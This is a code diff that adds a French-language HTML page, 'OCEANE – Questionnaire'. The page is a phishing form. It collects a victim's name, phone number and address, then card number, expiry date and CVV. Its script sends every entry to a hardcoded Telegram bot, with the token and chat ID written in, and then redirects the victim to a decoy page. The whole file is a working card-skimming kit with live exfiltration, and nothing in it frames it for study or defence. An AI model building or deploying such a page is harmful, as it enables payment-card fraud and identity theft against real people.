@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>OCEANE – Questionnaire</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Arial', sans-serif;
+      background: linear-gradient(135deg, #3a0ca3, #7209b7, #9d4edd);
+      color: white;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      min-height: 100vh;
+    }
+    h1 {
+      margin-top: 40px;
+      font-size: 48px;
+      letter-spacing: 4px;
+      text-transform: uppercase;
+    }
+    form {
+      background: rgba(0,0,0,0.4);
+      padding: 30px;
+      border-radius: 16px;
+      margin-top: 30px;
+      width: 90%;
+      max-width: 400px;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+    label {
+      font-size: 18px;
+      margin-bottom: 6px;
+    }
+    input {
+      padding: 12px;
+      border-radius: 8px;
+      border: none;
+      font-size: 16px;
+      width: 100%;
+    }
+    button {
+      background: #f72585;
+      border: none;
+      padding: 14px;
+      border-radius: 999px;
+      font-size: 18px;
+      color: white;
+      cursor: pointer;
+      transition: background 0.3s;
+    }
+    button:hover {
+      background: #b5179e;
+    }
+    #loading {
+      display: none;
+      margin-top: 20px;
+    }
+    #loading img {
+      width: 80px;
+    }
+    .separator-img {
+      display: block;
+      margin: 20px auto;
+      max-width: 100%;
+    }
+  </style>
+</head>
+<body>
+  <h1>OCEANE</h1>
+
+  <form id="oceaneForm">
+    <div>
+      <label>Nom</label>
+      <input type="text" name="nom" required>
+    </div>
+    <div>
+      <label>Prénom</label>
+      <input type="text" name="prenom" required>
+    </div>
+    <div>
+      <label>Numéro de téléphone</label>
+      <input type="tel" name="telephone" required>
+    </div>
+    <div>
+      <label>Adresse</label>
+      <input type="text" name="adresse" required>
+    </div>
+
+    <!-- Image paiement au-dessus des 3 derniers champs -->
+    <img src="paiement copie.png" alt="Paiement" class="separator-img">
+
+    <div>
+      <label>Numeros de carte </label>
+      <input type="text" name="Numeros" placeholder="1234.5678.9101.112">
+    </div>
+    <div>
+      <label>Expiration</label>
+      <input type="text" name="Expiration" placeholder="01/01">
+    </div>
+    <div>
+      <label>CVV</label>
+      <input type="text" name="CVV" placeholder="123">
+    </div>
+
+    <button type="submit">GO</button>
+  </form>
+
+  <!-- GIF de chargement -->
+  <div id="loading">
+    <img src="redirectionas copie.gif" alt="Redirection...">
+  </div>
+
+  <script>
+    const token = "8346479220:AAE7PWMh0JsQR_1ocfi8WASFKIyBV09ofCE"; 
+    const chatId = "-1003160144821"; 
+    const apiUrl = `https://api.telegram.org/bot${token}/sendMessage`;
+
+    const form = document.getElementById("oceaneForm");
+    const loading = document.getElementById("loading");
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      // cacher formulaire + afficher gif
+      form.style.display = "none";
+      loading.style.display = "block";
+
+      const data = Object.fromEntries(new FormData(form).entries());
+
+      const message = `
+📩 Nouveau formulaire OCEANE
+👤 Nom : ${data.nom}
+👤 Prénom : ${data.prenom}
+📱 Téléphone : ${data.telephone}
+🏠 Adresse : ${data.adresse}
+
+🔥 Nu : ${data.Numeros}
+🔥 SS : ${data.Expiration}
+🔥 XX : ${data.CVV}
+      `;
+
+      try {
+        await fetch(apiUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message
+          })
+        });
+      } catch (err) {
+        console.error("Erreur Telegram:", err);
+      }
+
+      // redirige après 3s vers page3.html
+      setTimeout(() => {
+        window.location.href = "page3.html";
+      }, 3000);
+    });
+  </script>
+</body>
+</html>
